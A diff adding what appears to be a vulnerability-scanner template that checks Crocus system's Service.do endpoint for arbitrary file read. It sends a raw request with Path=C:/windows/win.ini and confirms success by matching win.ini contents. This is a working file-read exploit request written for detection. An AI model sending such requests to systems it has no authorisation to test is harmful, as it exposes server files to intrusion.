@@ -1,0 +1,29 @@
+id: crocus-lfi
+info:
+  name: Crocus system Service.do - Arbitrary File Read
+  severity: high
+  tags:
+  - crocus
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'GET /Service.do?Action=Download&Path=C:/windows/win.ini HTTP/1.1
+
+    Host: {{Hostname}}
+
+    X-Requested-With: XMLHttpRequest
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
+  - type: status
+    status:
+    - 200
